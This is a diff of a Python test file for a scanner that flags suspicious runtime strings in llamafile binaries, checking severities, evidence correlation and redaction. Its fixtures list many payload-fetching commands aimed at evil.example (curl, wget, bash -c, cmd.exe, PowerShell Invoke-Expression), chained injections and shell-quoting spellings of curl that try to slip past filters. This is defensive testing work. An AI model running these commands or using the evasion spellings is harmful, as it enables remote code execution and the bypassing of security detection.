     assert coverage_checks[0].details["max_tokens"] == LLAMAFILE_RUNTIME_MAX_INTERPRETER_TOKENS
 
-    _assert_incomplete_llamafile_not_cached(binary, tmp_path / "interpreter-token-limit-cache")
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_RUNTIME_INTERPRETER_TOKEN_LIMIT_REASON)
 
 
 @pytest.mark.parametrize(
@@ -2410,7 +2322,7 @@ def test_llamafile_transfer_option_ambiguity_is_inconclusive_and_not_cached(
         for check in direct.checks
     )
 
-    _assert_incomplete_llamafile_not_cached(binary, tmp_path / "transfer-option-ambiguity-cache")
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_RUNTIME_TRANSFER_OPTION_AMBIGUOUS_REASON)
 
 
 def test_llamafile_utf16_ambiguity_is_inconclusive_and_not_cached(tmp_path: Path) -> None:
@@ -2428,7 +2340,7 @@ def test_llamafile_utf16_ambiguity_is_inconclusive_and_not_cached(tmp_path: Path
     assert coverage_checks[0].message == "Runtime bytes had conflicting UTF-16 byte-order interpretations"
     assert not any(check.name == "Llamafile Runtime String Analysis" for check in direct.checks)
 
-    _assert_incomplete_llamafile_not_cached(binary, tmp_path / "utf16-ambiguity-cache")
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_RUNTIME_UTF16_AMBIGUOUS_REASON)
 
 
 def test_llamafile_gguf_candidate_limit_is_inconclusive_and_not_cached(tmp_path: Path) -> None:
@@ -2448,7 +2360,7 @@ def test_llamafile_gguf_candidate_limit_is_inconclusive_and_not_cached(tmp_path:
     assert coverage_checks[0].message == ("Embedded GGUF candidate count exceeded the bounded structural probe limit")
     assert coverage_checks[0].details["max_candidates"] == LLAMAFILE_GGUF_MAX_HEADER_CANDIDATES
 
-    _assert_incomplete_llamafile_not_cached(binary, tmp_path / "gguf-candidate-limit-cache")
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_GGUF_CANDIDATE_SCAN_LIMIT_REASON)
 
 
 def test_llamafile_gguf_header_resource_limit_is_inconclusive_and_not_cached(tmp_path: Path) -> None:
@@ -2465,7 +2377,7 @@ def test_llamafile_gguf_header_resource_limit_is_inconclusive_and_not_cached(tmp
     assert len(checks) == 1
     assert checks[0].message == "Embedded GGUF header declares resource counts above the structural probe limit"
 
-    _assert_incomplete_llamafile_not_cached(binary, tmp_path / "gguf-header-resource-limit-cache")
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_GGUF_HEADER_LIMIT_REASON)
 
 
 def test_llamafile_rejected_header_does_not_hide_runtime_commands(
@@ -2501,7 +2413,7 @@ def test_llamafile_truncated_gguf_header_is_inconclusive_and_not_cached(tmp_path
     assert len(checks) == 1
     assert checks[0].message == "Embedded GGUF marker is truncated before its complete header"
 
-    _assert_incomplete_llamafile_not_cached(binary, tmp_path / "truncated-gguf-cache")
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_GGUF_HEADER_INCOMPLETE_REASON)
 
 
 @pytest.mark.parametrize("version", [4, 10_001])
@@ -2567,10 +2479,6 @@ def test_llamafile_middle_window_failure_retains_marker_probe_findings(
 
     assert result.metadata.get("scan_outcome") == INCONCLUSIVE_SCAN_OUTCOME
     assert any(issue.severity == IssueSeverity.CRITICAL for issue in result.issues)
-
-
-def test_llamafile_scanner_flags_suspicious_runtime_strings(tmp_path: Path) -> None:
-    _assert_llamafile_runtime_risk(tmp_path, ("suspicious.llamafile"), ("bash -c curl http://evil.example/payload.sh"))
 
 
 @pytest.mark.parametrize("encoding", ["utf-16le", "utf-16be"])
@@ -2658,6 +2566,15 @@ def test_llamafile_streaming_preserves_utf16_disambiguation_context(tmp_path: Pa
     assert not any(check.name == "Llamafile Runtime String Analysis" for check in result.checks)
 
 
+def _runtime_checks(tmp_path: Path, line: str) -> list[Check]:
+    binary = tmp_path / "runtime.llamafile"
+    binary.write_bytes(_build_llamafile_blob(runtime_lines=[line], embedded_payload=b""))
+    result = LlamafileScanner().scan(str(binary))
+    assert result.bytes_scanned == binary.stat().st_size
+    assert not result.metadata.get("analysis_incomplete")
+    return [check for check in result.checks if check.name == "Llamafile Runtime String Analysis"]
+
+
 def test_llamafile_scanner_redacts_sensitive_runtime_evidence(tmp_path: Path) -> None:
     binary = tmp_path / "sensitive-runtime.llamafile"
     binary.write_bytes(
@@ -2687,6 +2604,9 @@ def test_llamafile_scanner_redacts_sensitive_runtime_evidence(tmp_path: Path) ->
 @pytest.mark.parametrize(
     "runtime_line",
     [
+        "python -bcprint('https://evil.example/payload')",
+        "llamafile ; curl http://evil.example/payload.sh",
+        "INFO llama server listening on http://127.0.0.1:8080 ; curl http://evil.example/payload.sh",
         "curl --silent https://evil.example/payload.sh",
         "wget --quiet evil.example/payload.sh",
         'curl -H "X-Test: yes" https://evil.example/payload.sh',
@@ -2716,12 +2636,7 @@ def test_llamafile_scanner_redacts_sensitive_runtime_evidence(tmp_path: Path) ->
         "curl internal-host",
         "curl inter''nal-host",
         r"curl internal\-host",
-        r"c\u\r\l internal-host",
-        'c""url internal-host',
-        "c'u'rl internal-host",
-        "cu'r'l internal-host",
         "curl'.exe' internal-host",
-        "c'u'rl'.exe' internal-host",
         "$'curl' internal-host",
         '$"curl" internal-host',
         'curl "internal-"host',
@@ -2882,17 +2797,27 @@ def test_llamafile_scanner_redacts_sensitive_runtime_evidence(tmp_path: Path) ->
         "cmd.exe /s /c curl https://evil.example/payload.sh",
     ],
 )
-def test_llamafile_scanner_flags_remote_transfer_after_long_options(
-    tmp_path: Path,
-    runtime_line: str,
-) -> None:
-    binary = tmp_path / "remote-transfer-long-option.llamafile"
-    binary.write_bytes(_build_llamafile_blob(runtime_lines=[runtime_line]))
+def test_llamafile_scanner_correlates_remote_commands(tmp_path: Path, runtime_line: str) -> None:
+    (risk,) = _runtime_checks(tmp_path, runtime_line)
+    assert risk.status == CheckStatus.FAILED and risk.severity == IssueSeverity.CRITICAL
+    assert risk.details["correlated_evidence"]
 
-    result = LlamafileScanner().scan(str(binary))
 
-    runtime_issues = [issue for issue in result.issues if "Executable runtime contains" in issue.message]
-    assert any(issue.severity == IssueSeverity.CRITICAL for issue in runtime_issues)
+@pytest.mark.parametrize(
+    "runtime_line",
+    [
+        r"c\u\r\l internal-host",
+        'c""url internal-host',
+        "c'u'rl internal-host",
+        "cu'r'l internal-host",
+        "c'u'rl'.exe' internal-host",
+    ],
+)
+def test_shell_quoting_cannot_hide_a_remote_transfer(tmp_path: Path, runtime_line: str) -> None:
+    # The command prefilter can miss split spellings. Transfer analysis must still flag the endpoint.
+    (risk,) = _runtime_checks(tmp_path, runtime_line)
+    assert risk.status == CheckStatus.FAILED and risk.severity == IssueSeverity.CRITICAL
+    assert any("internal-host" in evidence for evidence in risk.details["network_evidence"])
 
 
 @pytest.mark.parametrize(
@@ -2943,29 +2868,10 @@ def test_llamafile_scanner_flags_remote_transfer_after_long_options(
         '"C:\\Program Files\\PowerShell\\7\\pwsh.exe" Invoke-Expression whoami',
     ],
 )
-def test_llamafile_scanner_flags_interpreter_commands_after_options(
-    tmp_path: Path,
-    runtime_line: str,
-) -> None:
-    binary = tmp_path / "interpreter-options.llamafile"
-    binary.write_bytes(_build_llamafile_blob(runtime_lines=[runtime_line]))
-
-    result = LlamafileScanner().scan(str(binary))
-
-    runtime_checks = [check for check in result.checks if check.name == "Llamafile Runtime String Analysis"]
-    assert len(runtime_checks) == 1
-    assert runtime_checks[0].severity == IssueSeverity.WARNING
-
-
-def test_llamafile_scanner_correlates_inline_python_command_with_network(tmp_path: Path) -> None:
-    binary = tmp_path / "inline-python-network.llamafile"
-    binary.write_bytes(_build_llamafile_blob(runtime_lines=["python -bcprint('https://evil.example/payload')"]))
-
-    result = LlamafileScanner().scan(str(binary))
-
-    runtime_checks = [check for check in result.checks if check.name == "Llamafile Runtime String Analysis"]
-    assert len(runtime_checks) == 1
-    assert runtime_checks[0].severity == IssueSeverity.CRITICAL
+def test_llamafile_scanner_flags_interpreter_commands_after_options(tmp_path: Path, runtime_line: str) -> None:
+    risks = _runtime_checks(tmp_path, runtime_line)
+    assert [risk.severity for risk in risks] == [IssueSeverity.WARNING]
+    assert risks[0].details["command_evidence"] and not risks[0].details["correlated_evidence"]
 
 
 @pytest.mark.parametrize(
@@ -2980,16 +2886,8 @@ def test_llamafile_scanner_correlates_inline_python_command_with_network(tmp_pat
         "xbash -l -c echo benign",
     ],
 )
-def test_llamafile_scanner_ignores_non_command_interpreter_near_matches(
-    tmp_path: Path,
-    runtime_line: str,
-) -> None:
-    binary = tmp_path / "interpreter-near-match.llamafile"
-    binary.write_bytes(_build_llamafile_blob(runtime_lines=[runtime_line]))
-
-    result = LlamafileScanner().scan(str(binary))
-
-    assert not any(check.name == "Llamafile Runtime String Analysis" for check in result.checks)
+def test_llamafile_scanner_ignores_non_command_interpreter_near_matches(tmp_path: Path, runtime_line: str) -> None:
+    assert _runtime_checks(tmp_path, runtime_line) == []
 
 
 @pytest.mark.parametrize(
@@ -3012,18 +2910,10 @@ def test_llamafile_scanner_ignores_non_command_interpreter_near_matches(
         "bash + foo -c echo https://docs.example/guide",
     ],
 )
-def test_llamafile_scanner_does_not_correlate_command_near_matches(
-    tmp_path: Path,
-    runtime_line: str,
-) -> None:
-    binary = tmp_path / "command-near-match.llamafile"
-    binary.write_bytes(_build_llamafile_blob(runtime_lines=[runtime_line]))
-
-    result = LlamafileScanner().scan(str(binary))
-
-    runtime_checks = [check for check in result.checks if check.name == "Llamafile Runtime String Analysis"]
-    assert runtime_checks
-    assert all(check.severity == IssueSeverity.INFO for check in runtime_checks)
+def test_llamafile_scanner_does_not_correlate_command_near_matches(tmp_path: Path, runtime_line: str) -> None:
+    (risk,) = _runtime_checks(tmp_path, runtime_line)
+    assert risk.severity == IssueSeverity.INFO
+    assert risk.details["network_evidence"] and not risk.details["command_evidence"]
 
 
 @pytest.mark.parametrize(
@@ -3138,17 +3028,10 @@ def test_llamafile_scanner_does_not_correlate_command_near_matches(
         "echo '$(f(){ curl internal-host; }; f)'",
     ],
 )
-def test_llamafile_scanner_does_not_correlate_non_transfer_command_text(
-    tmp_path: Path,
-    runtime_line: str,
-) -> None:
-    binary = tmp_path / "non-transfer-command-text.llamafile"
-    binary.write_bytes(_build_llamafile_blob(runtime_lines=[runtime_line]))
-
-    result = LlamafileScanner().scan(str(binary))
-
-    runtime_checks = [check for check in result.checks if check.name == "Llamafile Runtime String Analysis"]
-    assert all(check.severity != IssueSeverity.CRITICAL for check in runtime_checks)
+def test_llamafile_scanner_does_not_correlate_non_transfer_command_text(tmp_path: Path, runtime_line: str) -> None:
+    # Executing an interpreter can still be a warning when its apparent transfer is inert.
+    checks = _runtime_checks(tmp_path, runtime_line)
+    assert not any(c.severity == IssueSeverity.CRITICAL or c.details["correlated_evidence"] for c in checks)
 
 
 @pytest.mark.parametrize(
@@ -3168,20 +3051,13 @@ def test_llamafile_scanner_does_not_correlate_non_transfer_command_text(
         "curl --output internal-host http://localhost/payload",
         "curl localhost",
         "curl 2130706433",
-        "curl 0",
+        "curl --silent 0",
     ],
 )
-def test_llamafile_scanner_does_not_correlate_local_transfer_targets(
-    tmp_path: Path,
-    runtime_line: str,
-) -> None:
-    binary = tmp_path / "local-transfer.llamafile"
-    binary.write_bytes(_build_llamafile_blob(runtime_lines=[runtime_line]))
-
-    result = LlamafileScanner().scan(str(binary))
-
-    runtime_issues = [issue for issue in result.issues if "Executable runtime contains" in issue.message]
-    assert not any(issue.severity == IssueSeverity.CRITICAL for issue in runtime_issues)
+def test_llamafile_scanner_does_not_correlate_local_transfer_targets(tmp_path: Path, runtime_line: str) -> None:
+    risks = _runtime_checks(tmp_path, runtime_line)
+    assert [risk.severity for risk in risks] == [IssueSeverity.WARNING]
+    assert risks[0].details["command_evidence"] and not risks[0].details["correlated_evidence"]
 
 
 @pytest.mark.parametrize(
@@ -3195,68 +3071,29 @@ def test_llamafile_scanner_does_not_correlate_local_transfer_targets(
         "curl --oauth2-bearer=supersecret https://evil.example/payload.sh",
     ],
 )
-def test_llamafile_scanner_redacts_transfer_option_credentials(
-    tmp_path: Path,
-    runtime_line: str,
-) -> None:
-    binary = tmp_path / "remote-transfer-credentials.llamafile"
-    binary.write_bytes(_build_llamafile_blob(runtime_lines=[runtime_line]))
-
-    result = LlamafileScanner().scan(str(binary))
-
-    runtime_issues = [issue for issue in result.issues if "Executable runtime contains" in issue.message]
-    assert any(issue.severity == IssueSeverity.CRITICAL for issue in runtime_issues)
-    details = repr(runtime_issues[0].details)
-    assert "supersecret" not in details
-    assert "<redacted>" in details
+def test_llamafile_scanner_redacts_transfer_option_credentials(tmp_path: Path, runtime_line: str) -> None:
+    (risk,) = _runtime_checks(tmp_path, runtime_line)
+    assert risk.severity == IssueSeverity.CRITICAL
+    assert "supersecret" not in repr(risk.details)
+    assert any("<redacted>" in text for text in risk.details["correlated_evidence"])
 
 
-def test_llamafile_scanner_bounds_and_redacts_long_userinfo_evidence(tmp_path: Path) -> None:
-    binary = tmp_path / "long-userinfo.llamafile"
+@pytest.mark.parametrize("scheme", ["", "https://"])
+def test_llamafile_scanner_bounds_and_redacts_long_userinfo_evidence(tmp_path: Path, scheme: str) -> None:
     secret = "supersecret" * 200
-    binary.write_bytes(_build_llamafile_blob(runtime_lines=[f"curl user:{secret}@evil.example/payload"]))
-
-    result = LlamafileScanner().scan(str(binary))
-
-    runtime_issues = [issue for issue in result.issues if "Executable runtime contains" in issue.message]
-    assert any(issue.severity == IssueSeverity.CRITICAL for issue in runtime_issues)
-    details = repr(runtime_issues[0].details)
-    assert "supersecret" not in details
-    assert "<redacted>" in details
+    (risk,) = _runtime_checks(tmp_path, f"curl {scheme}user:{secret}@evil.example/payload")
+    assert risk.severity == IssueSeverity.CRITICAL
+    assert "supersecret" not in repr(risk.details)
+    (evidence,) = risk.details["correlated_evidence"]
+    assert evidence.startswith("curl ") and "<redacted>" in evidence
+    assert len(evidence) <= 200
 
 
 def test_llamafile_scanner_evidence_prefers_correlated_command_over_local_url(tmp_path: Path) -> None:
-    binary = tmp_path / "evidence-anchor.llamafile"
-    runtime_line = "http://localhost/ " + ("padding " * 180) + "bash -c curl http://evil.example/payload"
-    binary.write_bytes(_build_llamafile_blob(runtime_lines=[runtime_line]))
-
-    result = LlamafileScanner().scan(str(binary))
-
-    runtime_issues = [issue for issue in result.issues if "Executable runtime contains" in issue.message]
-    assert any(issue.severity == IssueSeverity.CRITICAL for issue in runtime_issues)
-    details = repr(runtime_issues[0].details)
-    assert "curl" in details
-    assert "evil.example" in details
-
-
-def test_llamafile_scanner_does_not_skip_mixed_safe_and_suspicious_runtime_string(tmp_path: Path) -> None:
-    _assert_llamafile_runtime_risk(tmp_path, ("mixed.llamafile"), ("llamafile ; curl http://evil.example/payload.sh"))
-
-
-def test_llamafile_scanner_allows_known_safe_runtime_fragments(tmp_path: Path) -> None:
-    binary = tmp_path / "safe-fragment.llamafile"
-    binary.write_bytes(
-        _build_llamafile_blob(
-            runtime_lines=[
-                "INFO llama server listening on http://127.0.0.1:8080",
-            ]
-        )
-    )
-
-    result = LlamafileScanner().scan(str(binary))
-
-    runtime_issues = [issue for issue in result.issues if "Executable runtime contains" in issue.message]
-    assert runtime_issues == []
+    command = "bash -c curl http://evil.example/payload"
+    (risk,) = _runtime_checks(tmp_path, "http://localhost/ " + ("padding " * 180) + command)
+    assert risk.severity == IssueSeverity.CRITICAL
+    assert any(command in text for text in risk.details["correlated_evidence"])
 
 
 @pytest.mark.parametrize(
@@ -3273,37 +3110,17 @@ def test_llamafile_scanner_allows_known_safe_runtime_fragments(tmp_path: Path) -
         "keywords: curl user@example.com for support",
     ],
 )
-def test_llamafile_scanner_ignores_bundled_runtime_command_near_matches(
-    tmp_path: Path,
-    runtime_line: str,
-) -> None:
-    binary = tmp_path / "runtime-command-near-match.llamafile"
-    binary.write_bytes(_build_llamafile_blob(runtime_lines=[runtime_line]))
-
-    result = LlamafileScanner().scan(str(binary))
-
-    assert not any(check.name == "Llamafile Runtime String Analysis" for check in result.checks)
+def test_llamafile_scanner_ignores_bundled_runtime_command_near_matches(tmp_path: Path, runtime_line: str) -> None:
+    assert _runtime_checks(tmp_path, runtime_line) == []
     command_hits: set[str] = set()
-    network_hits: set[str] = set()
-    LlamafileScanner()._merge_oversized_runtime_command_hits(
-        runtime_line.encode(),
-        command_hits,
-        network_hits,
-    )
-    assert command_hits == set()
-
-
-def test_llamafile_scanner_flags_mixed_safe_fragment_and_command_tokens(tmp_path: Path) -> None:
-    _assert_llamafile_runtime_risk(
-        tmp_path,
-        ("mixed-fragment.llamafile"),
-        ("INFO llama server listening on http://127.0.0.1:8080 ; curl http://evil.example/payload.sh"),
-    )
+    LlamafileScanner()._merge_oversized_runtime_command_hits(runtime_line.encode(), command_hits, set())
+    assert not command_hits
 
 
 @pytest.mark.parametrize(
     "runtime_line",
     [
+        "INFO llama server listening on http://127.0.0.1:8080",
         "%'18T connect(127.0.0.1:8080)",
         "%'18T connect(localhost)",
         "%'18T socket 127.0.0.1:8080",
@@ -3311,13 +3128,7 @@ def test_llamafile_scanner_flags_mixed_safe_fragment_and_command_tokens(tmp_path
     ],
 )
 def test_llamafile_scanner_allows_local_endpoint_runtime_fragments(tmp_path: Path, runtime_line: str) -> None:
-    binary = tmp_path / "local-endpoint-fragment.llamafile"
-    binary.write_bytes(_build_llamafile_blob(runtime_lines=[runtime_line]))
-
-    result = LlamafileScanner().scan(str(binary))
-
-    runtime_issues = [issue for issue in result.issues if "Executable runtime contains" in issue.message]
-    assert runtime_issues == []
+    assert _runtime_checks(tmp_path, runtime_line) == []
 
 
 @pytest.mark.parametrize(
@@ -3334,16 +3145,9 @@ def test_llamafile_scanner_allows_local_endpoint_runtime_fragments(tmp_path: Pat
     ],
 )
 def test_llamafile_scanner_flags_safe_fragments_with_remote_network_targets(tmp_path: Path, runtime_line: str) -> None:
-    binary = tmp_path / "remote-network-fragment.llamafile"
-    binary.write_bytes(_build_llamafile_blob(runtime_lines=[runtime_line]))
-
-    result = LlamafileScanner().scan(str(binary))
-
-    runtime_issues = [
-        issue for issue in result.issues if "Executable runtime contains network indicators" in issue.message
-    ]
-    assert runtime_issues
-    assert all(issue.severity == IssueSeverity.INFO for issue in runtime_issues)
+    (risk,) = _runtime_checks(tmp_path, runtime_line)
+    assert risk.severity == IssueSeverity.INFO
+    assert risk.details["network_evidence"] and not risk.details["command_evidence"]
 
 
 def test_llamafile_scanner_handles_truncated_binary(tmp_path: Path) -> None:
@@ -3409,20 +3213,3 @@ def test_llamafile_embedded_gguf_findings_include_location_mapping(tmp_path: Pat
     embedded_checks = [check for check in result.checks if check.name.startswith("Llamafile Embedded")]
     assert embedded_checks
     assert any((check.location or "").startswith("llamafile:") for check in embedded_checks)
-
-
-def _assert_llamafile_runtime_risk(tmp_path: Path, filename: str, runtime_line: str) -> None:
-    binary = tmp_path / filename
-    binary.write_bytes(
-        _build_llamafile_blob(
-            runtime_lines=[
-                runtime_line,
-            ]
-        )
-    )
-
-    result = LlamafileScanner().scan(str(binary))
-
-    runtime_issues = [issue for issue in result.issues if "Executable runtime contains" in issue.message]
-    assert runtime_issues
-    assert any(issue.severity == IssueSeverity.CRITICAL for issue in runtime_issues)
